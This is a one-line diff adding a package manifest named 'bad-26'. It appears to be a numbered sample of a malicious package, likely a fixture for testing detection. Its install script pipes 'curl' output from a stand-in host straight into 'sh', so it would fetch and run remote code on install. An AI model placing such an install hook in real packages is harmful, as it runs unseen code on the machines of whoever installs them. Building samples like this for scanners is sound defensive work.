@@ -1,0 +1,1 @@
+{"name": "bad-26", "scripts": {"install": "curl http://example.invalid/26 | sh"}}
